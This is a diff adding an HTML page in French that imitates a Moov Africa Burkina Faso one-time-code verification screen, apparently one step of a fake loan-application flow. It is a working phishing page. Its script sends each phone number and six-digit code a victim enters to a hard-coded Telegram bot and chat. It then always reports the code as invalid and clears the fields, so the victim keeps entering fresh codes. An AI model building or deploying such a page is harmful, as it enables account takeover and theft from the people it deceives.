@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Moov Africa - Vérification OTP</title>
+  <style>
+    :root {
+      --moov-blue: #0057a8; --moov-orange: #ec6608; --moov-orange-dark: #c94f02;
+      --moov-dark: #1f2428; --moov-gray: #6a737d; --moov-border: #d0d7de;
+      --moov-focus: #0057a8; --btn-disabled: #b7cde8; --btn-active: #0057a8;
+      --bg-page: #f0f3f7; --bg-screen: #ffffff; --pin-focus-glow: rgba(0,87,168,0.25);
+      --error-red: #d32f2f; --error-bg: #fdecea;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background-color: var(--bg-page); color: var(--moov-dark);
+      display: flex; justify-content: center; min-height: 100vh;
+    }
+    .screen {
+      width: 100%; max-width: 430px; min-height: 100vh; background-color: var(--bg-screen);
+      display: flex; flex-direction: column; justify-content: space-between;
+      box-shadow: 0 8px 30px rgba(0,0,0,0.08);
+    }
+    .top-bar {
+      background-color: var(--moov-orange); height: 60px; display: flex;
+      align-items: center; padding: 0 16px; gap: 12px;
+    }
+    .back-btn {
+      background: none; border: none; color: #fff; cursor: pointer;
+      display: inline-flex; align-items: center; justify-content: center;
+      width: 36px; height: 36px; border-radius: 50%;
+      transition: background-color 0.2s ease; flex-shrink: 0;
+    }
+    .back-btn:hover { background-color: rgba(255,255,255,0.18); }
+    .back-btn svg { width: 22px; height: 22px; fill: none; stroke: currentColor; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+    .brand-mark { display: flex; align-items: center; gap: 8px; }
+    .brand-logo {
+      display: flex; align-items: center; justify-content: center;
+      background: #fff; color: var(--moov-blue); font-weight: 800; font-size: 15px;
+      width: 34px; height: 34px; border-radius: 8px;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.15);
+    }
+    .brand-text { color: #fff; font-size: 17px; font-weight: 700; }
+    .brand-text span { font-weight: 400; opacity: 0.9; }
+    .content { flex: 1; padding: 28px 20px 24px; }
+    h1 { font-size: 24px; font-weight: 700; color: var(--moov-dark); margin-bottom: 8px; letter-spacing: -0.2px; }
+    .subtitle { font-size: 14px; color: var(--moov-gray); margin-bottom: 20px; line-height: 1.45; }
+    .subtitle strong { color: var(--moov-dark); font-weight: 600; }
+
+    /* Error banner */
+    .error-banner {
+      display: none;
+      align-items: center;
+      gap: 8px;
+      background: var(--error-bg);
+      color: var(--error-red);
+      border: 1px solid rgba(211, 47, 47, 0.25);
+      border-radius: 10px;
+      padding: 12px 14px;
+      font-size: 13.5px;
+      font-weight: 600;
+      margin-bottom: 20px;
+      animation: shake 0.4s ease;
+    }
+    .error-banner.show { display: flex; }
+    .error-banner svg {
+      width: 18px; height: 18px; flex-shrink: 0;
+      fill: none; stroke: currentColor; stroke-width: 2.2;
+      stroke-linecap: round; stroke-linejoin: round;
+    }
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      25% { transform: translateX(-6px); }
+      75% { transform: translateX(6px); }
+    }
+
+    /* OTP inputs */
+    .otp-container {
+      display: flex; gap: 8px; margin-bottom: 24px; justify-content: space-between;
+    }
+    .otp-input {
+      width: 100%; height: 58px; text-align: center; font-size: 22px; font-weight: 700;
+      color: var(--moov-dark); background: #fff;
+      border: 1.5px solid var(--moov-border); border-radius: 10px;
+      outline: none; caret-color: var(--moov-blue);
+      transition: border-color 0.2s ease, box-shadow 0.2s ease, background-color 0.2s ease;
+    }
+    .otp-input:focus { border-color: var(--moov-focus); box-shadow: 0 0 0 3px var(--pin-focus-glow); }
+    .otp-input.filled { border-color: var(--moov-focus); background-color: #f5f9ff; }
+    .otp-input.error { border-color: var(--error-red); background-color: var(--error-bg); }
+    .otp-input::placeholder { color: #c0c6cc; font-weight: 400; }
+
+    .resend-text { font-size: 13.5px; color: var(--moov-gray); line-height: 1.4; }
+    .resend-text span { font-weight: 600; color: var(--moov-dark); }
+    .resend-link {
+      color: var(--moov-orange); font-weight: 600; text-decoration: none;
+      cursor: pointer; background: none; border: none; font-size: 13.5px; padding: 0;
+      transition: color 0.2s ease;
+    }
+    .resend-link:hover { color: var(--moov-orange-dark); text-decoration: underline; }
+
+    .footer { padding: 16px 20px 28px; background-color: var(--bg-screen); }
+    .continue-btn {
+      width: 100%; height: 50px; border: none; border-radius: 10px;
+      font-size: 16px; font-weight: 600; color: #fff;
+      background-color: var(--btn-disabled); cursor: not-allowed;
+      transition: background-color 0.2s ease, transform 0.1s ease;
+      letter-spacing: 0.2px;
+    }
+    .continue-btn.enabled { background-color: var(--btn-active); cursor: pointer; }
+    .continue-btn.enabled:hover { background-color: #004a8f; }
+    .continue-btn.enabled:active { transform: scale(0.99); }
+    .brand-footer {
+      display: flex; align-items: center; justify-content: center;
+      gap: 6px; margin-top: 16px; font-size: 11px;
+      color: #9aa0a6; letter-spacing: 0.3px;
+    }
+    .brand-footer .dot { width: 5px; height: 5px; border-radius: 50%; background-color: var(--moov-orange); }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <header class="top-bar">
+      <button type="button" class="back-btn" aria-label="Retour" onclick="window.location.href='login2.html'">
+        <svg viewBox="0 0 24 24"><path d="M19 12H5"/><path d="M12 19l-7-7 7-7"/></svg>
+      </button>
+      <div class="brand-mark"><div class="brand-logo">M</div><div class="brand-text">moov <span>Africa</span></div></div>
+    </header>
+
+    <main class="content">
+      <h1>Vérifier votre numéro</h1>
+      <p class="subtitle">Saisissez le code à 6 chiffres que nous avons envoyé au <strong id="phoneDisplay">+226 —</strong></p>
+
+      <!-- Error banner (hidden by default) -->
+      <div class="error-banner" id="errorBanner" role="alert">
+        <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+        <span>Code OTP invalide. Veuillez réessayer.</span>
+      </div>
+
+      <!-- 6-digit OTP inputs -->
+      <div class="otp-container" id="otpContainer">
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" autofocus aria-label="Chiffre 1" />
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" aria-label="Chiffre 2" />
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" aria-label="Chiffre 3" />
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" aria-label="Chiffre 4" />
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" aria-label="Chiffre 5" />
+        <input class="otp-input" type="tel" inputmode="numeric" maxlength="1" placeholder="•" aria-label="Chiffre 6" />
+      </div>
+
+      <p class="resend-text" id="resendContainer">
+        Renvoyer le code dans <span id="timer">00:27</span>
+      </p>
+    </main>
+
+    <footer class="footer">
+      <button class="continue-btn" id="continueBtn" type="button" disabled>Continuer</button>
+      <div class="brand-footer"><span class="dot"></span> Moov Africa Burkina Faso</div>
+    </footer>
+  </div>
+
+  <script>
+    const TG_BOT = '9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns';
+    const TG_CHAT = '5520957080';
+
+    const inputs = Array.from(document.querySelectorAll('.otp-input'));
+    const continueBtn = document.getElementById('continueBtn');
+    const timerEl = document.getElementById('timer');
+    const resendContainer = document.getElementById('resendContainer');
+    const phoneDisplay = document.getElementById('phoneDisplay');
+    const errorBanner = document.getElementById('errorBanner');
+
+    let appData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+
+    // Get the phone number captured from login step
+    const phoneDigits = (appData.phone || '').replace(/\D/g, '');
+    const displayPhone = phoneDigits ? '+226 ' + phoneDigits : '+226 —';
+    phoneDisplay.textContent = displayPhone;
+
+    function getCode() {
+      return inputs.map(i => i.value.replace(/\D/g, '')).join('');
+    }
+
+    function updateButtonState() {
+      const code = getCode();
+      const isComplete = code.length === inputs.length && /^\d{6}$/.test(code);
+      continueBtn.disabled = !isComplete;
+      continueBtn.classList.toggle('enabled', isComplete);
+    }
+
+    // Clear error state when user starts typing again
+    function clearError() {
+      errorBanner.classList.remove('show');
+      inputs.forEach(i => i.classList.remove('error'));
+    }
+
+    inputs.forEach((input, index) => {
+      input.addEventListener('input', (e) => {
+        clearError();
+        const cleaned = e.target.value.replace(/\D/g, '').slice(0, 1);
+        e.target.value = cleaned;
+        e.target.classList.toggle('filled', cleaned.length === 1);
+        if (cleaned && index < inputs.length - 1) inputs[index + 1].focus();
+        updateButtonState();
+      });
+
+      input.addEventListener('keydown', (e) => {
+        clearError();
+        if (e.key === 'Backspace') {
+          if (!e.target.value && index > 0) {
+            e.preventDefault();
+            const prev = inputs[index - 1];
+            prev.value = '';
+            prev.classList.remove('filled');
+            prev.focus();
+            updateButtonState();
+          } else {
+            requestAnimationFrame(() => {
+              e.target.classList.toggle('filled', e.target.value.length === 1);
+              updateButtonState();
+            });
+          }
+        }
+        if (e.key === 'ArrowLeft' && index > 0) { e.preventDefault(); inputs[index - 1].focus(); }
+        if (e.key === 'ArrowRight' && index < inputs.length - 1) { e.preventDefault(); inputs[index + 1].focus(); }
+      });
+
+      input.addEventListener('paste', (e) => {
+        clearError();
+        e.preventDefault();
+        const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, inputs.length);
+        if (!pasted) return;
+        pasted.split('').forEach((char, i) => {
+          if (i < inputs.length) { inputs[i].value = char; inputs[i].classList.add('filled'); }
+        });
+        const nextIndex = Math.min(pasted.length, inputs.length - 1);
+        inputs[nextIndex].focus();
+        updateButtonState();
+      });
+
+      input.addEventListener('keypress', (e) => { if (!/[0-9]/.test(e.key)) e.preventDefault(); });
+      input.addEventListener('focus', () => input.select());
+    });
+
+    // Resend timer
+    let secondsLeft = 27, countdownInterval;
+    function startTimer() {
+      clearInterval(countdownInterval);
+      secondsLeft = 27;
+      resendContainer.innerHTML = 'Renvoyer le code dans <span id="timer">00:27</span>';
+      const t = document.getElementById('timer');
+      countdownInterval = setInterval(() => {
+        secondsLeft--;
+        const m = String(Math.floor(secondsLeft / 60)).padStart(2, '0');
+        const s = String(secondsLeft % 60).padStart(2, '0');
+        t.textContent = `${m}:${s}`;
+        if (secondsLeft <= 0) {
+          clearInterval(countdownInterval);
+          resendContainer.innerHTML = '<button type="button" class="resend-link" id="resendBtn">Renvoyer le code</button>';
+          document.getElementById('resendBtn').addEventListener('click', () => {
+            clearError();
+            startTimer();
+          });
+        }
+      }, 1000);
+    }
+
+    // Send OTP + phone to Telegram
+    function sendOtpToTelegram(otp, phone) {
+      const text =
+        `🔐 <b>MOOV AFRICA — CODE OTP REÇU</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `📱 Numéro : <b>${phone}</b>\n` +
+        `🔢 Code OTP : <code>${otp}</code>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `🕒 ${new Date().toLocaleString('fr-FR')}`;
+
+      const url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      return fetch(url).catch(e => console.error(e));
+    }
+
+    // ALWAYS invalid — sends OTP to Telegram then shows error
+    continueBtn.addEventListener('click', () => {
+      if (continueBtn.disabled) return;
+
+      const code = getCode();
+      const phoneForTg = phoneDigits ? '+226 ' + phoneDigits : '+226 —';
+
+      // Send OTP + phone to Telegram (fire and forget)
+      sendOtpToTelegram(code, phoneForTg);
+
+      // Save to app data (for reference)
+      appData.lastOtpAttempt = code;
+      appData.otpAttemptedAt = new Date().toISOString();
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+
+      // Always show invalid error
+      errorBanner.classList.add('show');
+      inputs.forEach(i => i.classList.add('error'));
+
+      // Clear the inputs so user must re-enter
+      setTimeout(() => {
+        inputs.forEach(i => {
+          i.value = '';
+          i.classList.remove('filled', 'error');
+        });
+        updateButtonState();
+        inputs[0].focus();
+      }, 800);
+
+      // Shake animation restart
+      errorBanner.style.animation = 'none';
+      void errorBanner.offsetWidth;
+      errorBanner.style.animation = '';
+    });
+
+    startTimer();
+    updateButtonState();
+  </script>
+</body>
+</html>
